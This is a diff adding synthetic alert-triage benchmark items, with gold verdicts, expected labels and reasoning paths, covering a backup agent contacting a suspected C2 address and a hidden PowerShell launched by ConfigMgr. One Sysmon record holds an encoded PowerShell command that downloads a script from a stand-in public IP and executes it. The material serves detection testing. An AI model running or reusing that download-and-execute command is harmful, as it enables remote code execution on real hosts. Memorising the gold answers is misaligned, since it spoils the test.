+    "revision v8 (design revision 4.8): gold triage_priority high -> medium; triage_path and the what_would_change line that said 'triage high (visibility limitation)' restated for T3; events, scenario identifier, context records, labels and every other field unchanged (manual review row 8c, docs/policy_table_review_rev4_8.md)"
+   ],
+   "events": [
+    {
+     "event_uid": "v7draft04_backup_agent_ti:1",
+     "dataset": "v7draft04_backup_agent_ti",
+     "record_ref": "v7draft04_backup_agent_ti.jsonl#1",
+     "timestamp": "2026-03-19T18:00:00Z",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2310",
+      "status": "approved",
+      "window_start": "2026-03-20T00:00:00Z",
+      "window_end": "2026-03-20T04:00:00Z",
+      "scope_hosts": [
+       "srv12"
+      ],
+      "scope_principals": [
+       "NT AUTHORITY\\SYSTEM"
+      ],
+      "mechanism": "vendor installer",
+      "mechanism_images": [
+       "bvsetup.exe"
+      ],
+      "publisher": "BackupVendor Ltd",
+      "approved_actions": [
+       {
+        "action_type": "package_install",
+        "package": "BackupVendor Agent",
+        "from_version": "9.3",
+        "to_version": "9.4.0.112",
+        "installer_image": "bvsetup.exe"
+       }
+      ],
+      "description": "Backup agent upgrade 9.3 -> 9.4",
+      "field_provenance": {
+       "change_id": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "status": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_start": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_end": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_hosts": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_principals": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism_images": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "publisher": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "approved_actions": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "description": "synthetic_schema: AEGIS change-record schema (not a product format)"
+      }
+     }
+    },
+    {
+     "event_uid": "v7draft04_backup_agent_ti:2",
+     "dataset": "v7draft04_backup_agent_ti",
+     "record_ref": "v7draft04_backup_agent_ti.jsonl#2",
+     "timestamp": "2026-03-20T01:05:12Z",
+     "event_id": 1,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "parent_process": "C:\\Windows\\System32\\services.exe",
+     "parent_process_id": 712,
+     "command_line": "\"C:\\Program Files\\BackupVendor\\bvagent.exe\" --sync --profile nightly",
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 772031,
+      "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}",
+      "FileVersion": "9.4.0.112"
+     }
+    },
+    {
+     "event_uid": "v7draft04_backup_agent_ti:3",
+     "dataset": "v7draft04_backup_agent_ti",
+     "record_ref": "v7draft04_backup_agent_ti.jsonl#3",
+     "timestamp": "2026-03-20T01:05:20Z",
+     "event_id": 3,
+     "hostname": "srv12",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Program Files\\BackupVendor\\bvagent.exe",
+     "process_id": 3320,
+     "source_ip": "10.40.1.12",
+     "dest_ip": "198.51.100.200",
+     "dest_port": 8443,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "network_connection",
+     "metadata": {
+      "EventRecordID": 772032,
+      "ProcessGuid": "{5a0e9c21-4b2f-65fa-3c01-000000002a00}"
+     }
+    },
+    {
+     "event_uid": "v7draft04_backup_agent_ti:4",
+     "dataset": "v7draft04_backup_agent_ti",
+     "record_ref": "v7draft04_backup_agent_ti.jsonl#4",
+     "timestamp": "2026-03-20T01:06:00Z",
+     "provider": "ThreatIntel",
+     "category": "threat_intel_match",
+     "dest_ip": "198.51.100.200",
+     "metadata": {
+      "feed": "community-c2-list",
+      "indicator": "198.51.100.200",
+      "indicator_type": "ipv4",
+      "match_type": "exact",
+      "matched_on": "observed_connection",
+      "matched_event": "v7draft04_backup_agent_ti:3",
+      "first_seen": "2026-03-02",
+      "last_seen": "2026-03-18",
+      "confidence": "medium",
+      "source_reliability": "community_unverified",
+      "threat_tags": [
+       "suspected_c2"
+      ],
+      "shared_infrastructure": null,
+      "sightings": 3,
+      "finding_basis": "external_sightings",
+      "first_seen_kind": "original_observation",
+      "first_seen_ref": "community-c2-list submission 4471 (original reporter sighting)",
+      "field_provenance": {
+       "feed": "synthetic_schema: AEGIS TI-match schema",
+       "indicator": "synthetic_schema: AEGIS TI-match schema",
+       "indicator_type": "synthetic_schema: AEGIS TI-match schema",
+       "match_type": "synthetic_schema: AEGIS TI-match schema",
+       "matched_on": "synthetic_schema: AEGIS TI-match schema",
+       "matched_event": "synthetic_schema: AEGIS TI-match schema",
+       "first_seen": "synthetic_schema: AEGIS TI-match schema",
+       "last_seen": "synthetic_schema: AEGIS TI-match schema",
+       "confidence": "synthetic_schema: AEGIS TI-match schema",
+       "source_reliability": "synthetic_schema: AEGIS TI-match schema",
+       "threat_tags": "synthetic_schema: AEGIS TI-match schema",
+       "shared_infrastructure": "synthetic_schema: AEGIS TI-match schema",
+       "sightings": "synthetic_schema: AEGIS TI-match schema",
+       "finding_basis": "synthetic_schema: AEGIS TI-match schema",
+       "first_seen_kind": "synthetic_schema: AEGIS TI-match schema",
+       "first_seen_ref": "synthetic_schema: AEGIS TI-match schema"
+      }
+     }
+    },
+    {
+     "event_uid": "v7draft04_backup_agent_ti:5",
+     "dataset": "v7draft04_backup_agent_ti",
+     "record_ref": "v7draft04_backup_agent_ti.jsonl#5",
+     "timestamp": "2026-03-01T00:00:00Z",
+     "provider": "VendorDocs",
+     "category": "endpoint_reference",
+     "metadata": {
+      "publisher": "BackupVendor Ltd",
+      "process": "bvagent.exe",
+      "list_version": "2026-03-01",
+      "covers_versions": [
+       "9.3"
+      ],
+      "endpoints": [
+       "203.0.113.40",
+       "203.0.113.41"
+      ],
+      "source": "vendor_official",
+      "retrieved_at": "2026-03-05T10:00:00Z",
+      "document_sha256": "6106e03c8eb4af90272a44f3ca19756b7bf5214b8d4bb7062cf1f6c620d3e09c",
+      "field_provenance": {
+       "publisher": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "process": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "list_version": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "covers_versions": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "endpoints": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "source": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "retrieved_at": "synthetic_schema: AEGIS vendor endpoint-list record",
+       "document_sha256": "aegis_derived: SHA-256 of the retrieved vendor document, computed by AEGIS at retrieval"
+      }
+     }
+    }
+   ],
+   "content_sha256": "cd3660a25e569409f62ba54efcabb2ea2fbf7bde78053e7c98625b26bd22a147"
+  },
+  {
+   "draft_id": "v7draft05_change_window_public_download",
+   "title": "During a ConfigMgr change window, CcmExec-launched hidden PowerShell downloads a script from a public IP and instructs its execution",
+   "gold": {
+    "verdict": "insufficient_evidence",
+    "compromise_assessment": "undetermined",
+    "triage_priority": "high"
+   },
+   "telemetry_groups": [
+    {
+     "group": "G1",
+     "event_uids": [
+      "v7draft05_change_window_public_download:2"
+     ],
+     "behaviour_instance": "process start (ProcessGuid ...3f00)",
+     "summary": "CcmExec -> powershell -WindowStyle Hidden -EncodedCommand (decodes to DownloadFile http://198.51.100.23/inv.ps1 -> C:\\Users\\Public\\inv.ps1; & that file)",
+     "expected_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "incorrect_labels_note": "sanctioned_admin_activity is wrong for this group and carries no weight"
+    },
+    {
+     "group": "G2",
+     "event_uids": [
+      "v7draft05_change_window_public_download:3",
+      "v7draft05_change_window_public_download:4"
+     ],
+     "behaviour_instance": "one network behaviour: connection + its HTTP transaction",
+     "summary": "powershell (same instance) -> 198.51.100.23:80; transparent proxy GET /inv.ps1 200, 4,812 bytes",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour",
+      "command_interpreter_execution"
+     ]
+    },
+    {
+     "group": "G3",
+     "event_uids": [
+      "v7draft05_change_window_public_download:5"
+     ],
+     "behaviour_instance": "file write at the path named in the command",
+     "summary": "powershell (same instance) creates C:\\Users\\Public\\inv.ps1",
+     "expected_labels": [
+      "ingress_tool_transfer"
+     ],
+     "acceptable_labels": [
+      "ingress_tool_transfer",
+      "unknown_behaviour"
+     ]
+    }
+   ],
+   "context_records": [
+    {
+     "record": "X1",
+     "event_uids": [
+      "v7draft05_change_window_public_download:1"
+     ],
+     "kind": "change_record",
+     "facts": "approved change: ws44, 09:00-13:00, ConfigMgr/ccmexec.exe; no principal, no approved action, no destinations"
+    }
+   ],
+   "context_applicability": [
+    {
+     "record": "X1",
+     "applies_to": "v7draft05_change_window_public_download:2",
+     "result": "PARTIAL",
+     "dimensions": {
+      "status": "match",
+      "host": "match",
+      "time": "match",
+      "mechanism": "match",
+      "principal": "undeclared",
+      "independent_telemetry": "match",
+      "action": "undeclared"
+     },
+     "note": "PARTIAL: cannot explain the activity; equally, it is not evidence of malicious intent"
+    }
+   ],
+   "provenance": {
+    "process_identity": "ws44|guid:{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+    "red_flag_roots": [
+     "PI:ws44|guid:{3e7d2b90-88c1-65fd-7d02-000000003f00}"
+    ],
+    "entailment": "the destination and the file path appear literally in the decoded command"
+   },
+   "expected_indicators": [
+    {
+     "id": "P2",
+     "tier": "suspicious pattern (one indicator; does not establish M alone)",
+     "refs": [
+      "v7draft05_change_window_public_download:2",
+      "v7draft05_change_window_public_download:3",
+      "v7draft05_change_window_public_download:4",
+      "v7draft05_change_window_public_download:5"
+     ],
+     "anchor": "G1 labelled ingress_tool_transfer or obfuscated_command",
+     "facts": "download + execute instructed; connection from the same instance to the cradle host within 2 s; concealment; transfer confirmed"
+    }
+   ],
+   "expected_red_flags": {
+    "v7draft05_change_window_public_download:2": [
+     "RF1_download_cradle",
+     "RF2_hidden_window"
+    ],
+    "v7draft05_change_window_public_download:3": [
+     "RF4_public_destination_of_encoded_or_cradle_process"
+    ],
+    "v7draft05_change_window_public_download:5": [
+     "RF5_script_or_executable_in_user_writable_path"
+    ]
+   },
+   "activity_states": {
+    "download_requested": true,
+    "download_attempted": true,
+    "transfer_confirmed": true,
+    "execution_instructed": true,
+    "execution_observed": false,
+    "harmful_execution_confirmed": false
+   },
+   "independence_analysis": {
+    "P2": {
+     "behaviour_provenance": "root PI ...3f00",
+     "evidence_provenance": "local: Sysmon 1 990411 (decoded command), Sysmon 3 990412, proxy pxy-20260322-0004411",
+     "observables": [
+      "process ...3f00",
+      "destination 198.51.100.23",
+      "file C:\\Users\\Public\\inv.ps1"
+     ]
+    },
+    "candidate_corroborators": [
+     {
+      "candidate": "RF1/RF2 (cradle, hidden window)",
+      "result": "not independent: same root and derived from the P2 command (I-1, I-6)"
+     },
+     {
+      "candidate": "RF4 (public destination)",
+      "result": "not independent: same root (consequence of the P2 command); also single-counted with any TI on that destination (I-3)"
+     },
+     {
+      "candidate": "RF5 (script written to C:\\Users\\Public)",
+      "result": "not independent: the path is entailed by the P2 command -> same root (I-1)"
+     },
+     {
+      "candidate": "change record X1",
+      "result": "PARTIAL context: neither benign explanation nor malicious evidence"
+     },
+     {
+      "candidate": "external TI on 198.51.100.23 or on the transferred file's hash",
+      "result": "none present"
+     }
+    ],
+    "conclusion": "no independent positive corroboration -> the SP stays one indicator -> no M"
+   },
+   "aggregation_path": "AGG-2.4: P2 is established as a suspicious pattern (one indicator; an SP never establishes M alone, R-1). Every red flag shares its behaviour root or is derived from its command, so none corroborates it (I-1, I-6). No external TI exists that could corroborate it under the same-observable rule (I-2). The change is PARTIAL: no benign explanation, no evidence of intent -> no M -> V4 insufficient_evidence.",
+   "compromise_path": "COMP-1.5: maliciousness is not established, so no compromise level applies -> undetermined. Activity states are reported separately: download requested, download attempted, transfer confirmed, execution instructed; execution NOT observed (R-5: the stager's own process start is not execution of the downloaded content); harmful execution not confirmed. Neither transfer confirmation nor execution instruction establishes execution or compromise.",
+   "triage_path": "TRIAGE-2.4 T2 high (R-3): an unexplained suspicious pattern. T1 critical is NOT met: no execution of the downloaded content is observed, no known malicious content, no S, no M-establishing pattern, compromise not probable/confirmed, and the uncovered red flags sit on one provenance root (fewer than 3).",
+   "evidence_for": [
+    {
+     "claim": "a concealed download-and-execute command ran under the ConfigMgr client",
+     "refs": [
+      "v7draft05_change_window_public_download:2"
+     ],
+     "check": "decoded DownloadFile + &; encoded + hidden"
+    },
+    {
+     "claim": "content was transferred to the host",
+     "refs": [
+      "v7draft05_change_window_public_download:3",
+      "v7draft05_change_window_public_download:4",
+      "v7draft05_change_window_public_download:5"
+     ],
+     "check": "connection; HTTP 200, 4,812 bytes; file at target path"
+    },
+    {
+     "claim": "no record explains this action, and nothing shows what the content did",
+     "refs": [
+      "v7draft05_change_window_public_download:1"
+     ],
+     "check": "PARTIAL; no execution evidence"
+    }
+   ],
+   "evidence_against": [
+    {
+     "claim": "for 'insufficient': the pattern is strongly suspicious and its context is unapproved; many analysts would call it malicious",
+     "refs": [
+      "v7draft05_change_window_public_download:2",
+      "v7draft05_change_window_public_download:3"
+     ]
+    },
+    {
+     "claim": "for 'insufficient': the activity falls in an approved ConfigMgr window for this host, so a legitimate but undocumented script is possible",
+     "refs": [
+      "v7draft05_change_window_public_download:1",
+      "v7draft05_change_window_public_download:2"
+     ]
+    }
+   ],
+   "telemetry_gaps": [
+    "PowerShell script-block logging (would show inv.ps1 content and execution)",
+    "hash/content of inv.ps1",
+    "ConfigMgr script approval and status records for ws44",
+    "reputation and owner of 198.51.100.23"
+   ],
+   "what_would_change": [
+    "verdict -> malicious (any ONE of): (a) a high-tier TI match (S2) on 198.51.100.23; (b) a corroboration-grade medium TI match on 198.51.100.23 (vetted source, exact, matched on connection record 990412, <= 90 days, confidence >= medium, shared_infrastructure explicitly false, finding_basis external and first_seen before 10:21:07 - the same-observable exception I-2); (c) such a TI match on the SHA-256 of inv.ps1, only if an admissible content-hash record (here an EDR file record with documented hash, algorithm, path, time and process fields; NOT Sysmon 29, which covers only PE files) of C:\\Users\\Public\\inv.ps1 from the same process instance after the transfer ties the hash to the transferred content (I-2f); or (d) an independent supported U or SP, or an independent uncovered red flag, on a different root and observable. TI on the destination and on the payload hash together count once (I-4). NOT sufficient: unverified/community medium TI; TI whose finding derives from this telemetry; more red flags on the same root; transfer confirmation; execution instruction. (Payload analysis is outside this experiment's scope and is not an evidence pathway.)",
+    "compromise -> attempted: maliciousness established (above) while execution of inv.ps1 is still not observed (download attempted or transfer confirmed is the attempt evidence)",
+    "compromise -> probable: maliciousness established AND execution of inv.ps1 observed (PowerShell 4104 script-block record for that path/content, a process whose image or script argument is the file, or an AMSI/EDR execution record)",
+    "compromise -> confirmed: harmful execution confirmed (execution observed AND an S, M-establishing pattern, or corroborated U attributable to the executed content)",
+    "triage -> critical: execution of inv.ps1 observed (even before maliciousness is established); known malicious content (S2 on the tied hash of inv.ps1); any S; or >= 3 distinct uncovered red-flag roots",
+    "verdict -> benign: an approval that FULLY covers this exact script text (content-linked; destination and path entailed) and is consistent with what ran",
+    "verdict -> conflicting: such a FULL approval plus independently established harmful activity outside its scope, linked to it"
+   ],
+   "alternative_outcomes": {
+    "insufficient_evidence": "selected: one suspicious pattern, no independent positive malicious evidence, no explanation",
+    "malicious": "rejected: would need positive malicious evidence beyond an unauthorised-looking download (D-13 principle)",
+    "conflicting": "rejected: PARTIAL context is not legitimate authorisation",
+    "benign": "rejected: no applicable explanation; uncovered red flags"
+   },
+   "label_sensitivity": {
+    "verdict_c4_vs_c1": "INVARIANT",
+    "reachable_verdicts": [
+     "insufficient_evidence"
+    ],
+    "triage_c4_vs_c1": "INVARIANT (high with a supported anchor on G1 via the unexplained SP; high without it via the uncovered red flags)",
+    "d0_labels": {
+     "G1": [
+      "ingress_tool_transfer",
+      "obfuscated_command",
+      "command_interpreter_execution"
+     ],
+     "G2": [
+      "unknown_behaviour"
+     ],
+     "G3": [
+      "unknown_behaviour"
+     ]
+    },
+    "d0_verdict": "insufficient_evidence",
+    "d0_equals_gold": true,
+    "c4_can_beat_d0": false
+   },
+   "changes_from_v6": [
+    "dataset renamed (v7); events unchanged in content; gold unchanged (manual review row 9a)",
+    "proxy record 4 is attributed to the PowerShell instance only because exactly one process (that instance) has a connection with the same source IP, destination IP and port within 5 s (PROV-1.4, decision 6); activity states now list file created and content hash recorded separately (decision 7)"
+   ],
+   "events": [
+    {
+     "event_uid": "v7draft05_change_window_public_download:1",
+     "dataset": "v7draft05_change_window_public_download",
+     "record_ref": "v7draft05_change_window_public_download.jsonl#1",
+     "timestamp": "2026-03-21T15:00:00Z",
+     "provider": "ITSM",
+     "category": "change_record",
+     "metadata": {
+      "change_id": "CHG-2335",
+      "status": "approved",
+      "window_start": "2026-03-22T09:00:00Z",
+      "window_end": "2026-03-22T13:00:00Z",
+      "scope_hosts": [
+       "ws44"
+      ],
+      "mechanism": "ConfigMgr",
+      "mechanism_images": [
+       "ccmexec.exe"
+      ],
+      "description": "ConfigMgr inventory script rollout",
+      "field_provenance": {
+       "change_id": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "status": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_start": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "window_end": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "scope_hosts": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "mechanism_images": "synthetic_schema: AEGIS change-record schema (not a product format)",
+       "description": "synthetic_schema: AEGIS change-record schema (not a product format)"
+      }
+     }
+    },
+    {
+     "event_uid": "v7draft05_change_window_public_download:2",
+     "dataset": "v7draft05_change_window_public_download",
+     "record_ref": "v7draft05_change_window_public_download.jsonl#2",
+     "timestamp": "2026-03-22T10:21:07Z",
+     "event_id": 1,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "parent_process": "C:\\Windows\\CCM\\CcmExec.exe",
+     "parent_process_id": 2210,
+     "command_line": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand KABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAEYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADIAMwAvAGkAbgB2AC4AcABzADEAJwAsACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABpAG4AdgAuAHAAcwAxACcAKQA7ACAAJgAgACcAQwA6AFwAVQBzAGUAcgBzAFwAUAB1AGIAbABpAGMAXABpAG4AdgAuAHAAcwAxACcA",
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "process_creation",
+     "metadata": {
+      "EventRecordID": 990411,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+      "IntegrityLevel": "System"
+     }
+    },
+    {
+     "event_uid": "v7draft05_change_window_public_download:3",
+     "dataset": "v7draft05_change_window_public_download",
+     "record_ref": "v7draft05_change_window_public_download.jsonl#3",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "event_id": 3,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "source_ip": "10.30.4.44",
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "network_connection",
+     "metadata": {
+      "EventRecordID": 990412,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}"
+     }
+    },
+    {
+     "event_uid": "v7draft05_change_window_public_download:4",
+     "dataset": "v7draft05_change_window_public_download",
+     "record_ref": "v7draft05_change_window_public_download.jsonl#4",
+     "timestamp": "2026-03-22T10:21:09Z",
+     "source_ip": "10.30.4.44",
+     "dest_ip": "198.51.100.23",
+     "dest_port": 80,
+     "provider": "WebProxy",
+     "category": "proxy_http",
+     "metadata": {
+      "source_record_id": "pxy-20260322-0004411",
+      "proxy_mode": "transparent",
+      "method": "GET",
+      "url": "http://198.51.100.23/inv.ps1",
+      "status": 200,
+      "bytes_received": 4812,
+      "content_type": "text/plain"
+     }
+    },
+    {
+     "event_uid": "v7draft05_change_window_public_download:5",
+     "dataset": "v7draft05_change_window_public_download",
+     "record_ref": "v7draft05_change_window_public_download.jsonl#5",
+     "timestamp": "2026-03-22T10:21:10Z",
+     "event_id": 11,
+     "hostname": "ws44",
+     "username": "NT AUTHORITY\\SYSTEM",
+     "process_name": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "process_id": 6602,
+     "provider": "Microsoft-Windows-Sysmon",
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "category": "file_creation",
+     "metadata": {
+      "EventRecordID": 990413,
+      "ProcessGuid": "{3e7d2b90-88c1-65fd-7d02-000000003f00}",
+      "TargetFilename": "C:\\Users\\Public\\inv.ps1"
+     }
+    }
+   ],
+   "content_sha256": "8898faa22caebe8812caf6f8ab8110ed837a80c22a108e6438f61ad1e5407fb1"
+  }
+ ]
+}
